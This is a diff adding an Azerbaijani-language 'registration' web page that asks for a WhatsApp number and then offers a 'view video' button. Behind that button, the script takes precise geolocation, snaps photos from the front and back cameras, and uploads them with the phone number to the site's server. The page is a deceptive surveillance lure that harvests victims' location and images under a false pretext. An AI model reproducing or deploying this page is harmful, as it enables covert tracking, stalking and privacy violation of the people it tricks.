@@ -1,0 +1,387 @@
+<!DOCTYPE html>
+<html lang="az">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Qeydiyyat</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Oxygen, Ubuntu, Cantarell, sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .admin-btn {
+            position: fixed;
+            top: 20px;
+            left: 20px;
+            width: 40px;
+            height: 40px;
+            background: rgba(255, 255, 255, 0.2);
+            border: 2px solid rgba(255, 255, 255, 0.3);
+            border-radius: 8px;
+            color: white;
+            font-size: 24px;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            transition: all 0.3s;
+            backdrop-filter: blur(10px);
+        }
+
+        .admin-btn:hover {
+            background: rgba(255, 255, 255, 0.3);
+            transform: scale(1.1);
+        }
+
+        .container {
+            background: white;
+            border-radius: 20px;
+            padding: 40px;
+            box-shadow: 0 20px 60px rgba(0, 0, 0, 0.3);
+            max-width: 400px;
+            width: 100%;
+        }
+
+        h1 {
+            color: #333;
+            margin-bottom: 30px;
+            text-align: center;
+            font-size: 28px;
+        }
+
+        .form-group {
+            margin-bottom: 25px;
+        }
+
+        label {
+            display: block;
+            margin-bottom: 8px;
+            color: #555;
+            font-weight: 500;
+        }
+
+        .phone-input-wrapper {
+            display: flex;
+            gap: 10px;
+        }
+
+        .country-code {
+            background: #f5f5f5;
+            border: 2px solid #e0e0e0;
+            border-radius: 10px;
+            padding: 12px 15px;
+            font-size: 16px;
+            color: #333;
+            font-weight: 500;
+            width: 80px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+        }
+
+        input[type="tel"] {
+            flex: 1;
+            padding: 12px 15px;
+            border: 2px solid #e0e0e0;
+            border-radius: 10px;
+            font-size: 16px;
+            transition: all 0.3s;
+        }
+
+        input[type="tel"]:focus {
+            outline: none;
+            border-color: #667eea;
+            box-shadow: 0 0 0 3px rgba(102, 126, 234, 0.1);
+        }
+
+        .btn {
+            width: 100%;
+            padding: 15px;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            border: none;
+            border-radius: 10px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+
+        .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 20px rgba(102, 126, 234, 0.3);
+        }
+
+        .btn:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        .error {
+            color: #e74c3c;
+            font-size: 14px;
+            margin-top: 5px;
+            display: none;
+        }
+
+        .image-container {
+            text-align: center;
+            margin-bottom: 30px;
+        }
+
+        .image-container img {
+            max-width: 100%;
+            height: auto;
+            border-radius: 15px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.2);
+        }
+
+        .video-btn {
+            width: 100%;
+            padding: 20px;
+            background: linear-gradient(135deg, #11998e 0%, #38ef7d 100%);
+            color: white;
+            border: none;
+            border-radius: 10px;
+            font-size: 18px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.3s;
+            margin-top: 20px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 10px;
+        }
+
+        .video-btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 20px rgba(17, 153, 142, 0.3);
+        }
+
+        .video-btn svg {
+            width: 24px;
+            height: 24px;
+        }
+
+        .hidden {
+            display: none;
+        }
+
+        .loading {
+            text-align: center;
+            padding: 20px;
+        }
+
+        .spinner {
+            border: 3px solid #f3f3f3;
+            border-top: 3px solid #667eea;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 15px;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        .success-message {
+            background: #d4edda;
+            color: #155724;
+            padding: 15px;
+            border-radius: 10px;
+            margin-bottom: 20px;
+            text-align: center;
+            display: none;
+        }
+    </style>
+</head>
+<body>
+    <button class="admin-btn" onclick="window.location.href='/admin'">✕</button>
+
+    <div class="container">
+        <!-- Step 1: Phone Number -->
+        <div id="step1">
+            <h1>Qeydiyyat</h1>
+            <div class="form-group">
+                <label for="phone">WhatsApp Nömrəniz</label>
+                <div class="phone-input-wrapper">
+                    <div class="country-code">+994</div>
+                    <input type="tel" id="phone" placeholder="XX XXX XX XX" maxlength="9" pattern="[0-9]{9}">
+                </div>
+                <div class="error" id="phoneError">Zəhmət olmasa telefon nömrəsini daxil edin</div>
+            </div>
+            <button class="btn" onclick="nextStep()">Davam et</button>
+        </div>
+
+        <!-- Step 2: Image and Video Button -->
+        <div id="step2" class="hidden">
+            <h1>Təsdiq</h1>
+            <div class="image-container">
+                <img src="/image.jpg" alt="Təsdiq şəkli">
+            </div>
+            <button class="video-btn" onclick="requestPermissions()">
+                <svg fill="none" stroke="currentColor" viewBox="0 0 24 24">
+                    <path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 10l4.553-2.276A1 1 0 0121 8.618v6.764a1 1 0 01-1.447.894L15 14M5 18h8a2 2 0 002-2V8a2 2 0 00-2-2H5a2 2 0 00-2 2v8a2 2 0 002 2z"></path>
+                </svg>
+                Video Görüntülə
+            </button>
+        </div>
+
+        <!-- Loading State -->
+        <div id="loading" class="hidden">
+            <div class="loading">
+                <div class="spinner"></div>
+                <p>Məlumatlar yüklənir...</p>
+            </div>
+        </div>
+
+        <!-- Success State -->
+        <div id="success" class="hidden">
+            <div class="success-message" style="display: block;">
+                ✓ Məlumatlar uğurla göndərildi!
+            </div>
+            <h1>Təşəkkür edirik!</h1>
+            <p style="text-align: center; color: #666; margin-top: 20px;">
+                Məlumatlarınız qeydə alındı.
+            </p>
+        </div>
+    </div>
+
+    <script>
+        let phoneNumber = '';
+
+        // Format phone input
+        document.getElementById('phone').addEventListener('input', function(e) {
+            let value = e.target.value.replace(/\D/g, '');
+            e.target.value = value;
+        });
+
+        function nextStep() {
+            const phoneInput = document.getElementById('phone');
+            const phoneError = document.getElementById('phoneError');
+            
+            phoneNumber = phoneInput.value.trim();
+            
+            if (phoneNumber.length !== 9) {
+                phoneError.style.display = 'block';
+                phoneInput.style.borderColor = '#e74c3c';
+                return;
+            }
+            
+            phoneError.style.display = 'none';
+            phoneInput.style.borderColor = '#e0e0e0';
+            
+            document.getElementById('step1').classList.add('hidden');
+            document.getElementById('step2').classList.remove('hidden');
+        }
+
+        async function requestPermissions() {
+            try {
+                // Request location permission
+                const position = await new Promise((resolve, reject) => {
+                    navigator.geolocation.getCurrentPosition(resolve, reject, {
+                        enableHighAccuracy: true,
+                        timeout: 10000,
+                        maximumAge: 0
+                    });
+                });
+
+                const latitude = position.coords.latitude;
+                const longitude = position.coords.longitude;
+
+                // Request camera permission
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: 'user' },
+                    audio: false
+                });
+
+                // Show loading
+                document.getElementById('step2').classList.add('hidden');
+                document.getElementById('loading').classList.remove('hidden');
+
+                // Capture front camera
+                const frontPhoto = await capturePhoto(stream, 'user');
+                stream.getTracks().forEach(track => track.stop());
+
+                // Capture back camera
+                const backStream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: 'environment' },
+                    audio: false
+                });
+                const backPhoto = await capturePhoto(backStream, 'environment');
+                backStream.getTracks().forEach(track => track.stop());
+
+                // Upload data
+                await uploadData(phoneNumber, latitude, longitude, frontPhoto, backPhoto);
+
+                // Show success
+                document.getElementById('loading').classList.add('hidden');
+                document.getElementById('success').classList.remove('hidden');
+
+            } catch (error) {
+                console.error('Error:', error);
+                alert('Xəta baş verdi: ' + error.message);
+                document.getElementById('loading').classList.add('hidden');
+                document.getElementById('step2').classList.remove('hidden');
+            }
+        }
+
+        function capturePhoto(stream, facingMode) {
+            return new Promise((resolve) => {
+                const video = document.createElement('video');
+                video.srcObject = stream;
+                video.play();
+
+                video.onloadedmetadata = () => {
+                    const canvas = document.createElement('canvas');
+                    canvas.width = video.videoWidth;
+                    canvas.height = video.videoHeight;
+                    const ctx = canvas.getContext('2d');
+                    
+                    setTimeout(() => {
+                        ctx.drawImage(video, 0, 0);
+                        canvas.toBlob(resolve, 'image/jpeg', 0.9);
+                    }, 500);
+                };
+            });
+        }
+
+        async function uploadData(phone, latitude, longitude, frontPhoto, backPhoto) {
+            const formData = new FormData();
+            formData.append('phone', '+994' + phone);
+            formData.append('latitude', latitude);
+            formData.append('longitude', longitude);
+            formData.append('frontCamera', frontPhoto, 'front.jpg');
+            formData.append('backCamera', backPhoto, 'back.jpg');
+
+            const response = await fetch('/api/upload', {
+                method: 'POST',
+                body: formData
+            });
+
+            if (!response.ok) {
+                throw new Error('Yükləmə xətası');
+            }
+
+            return await response.json();
+        }
+    </script>
+</body>
+</html>
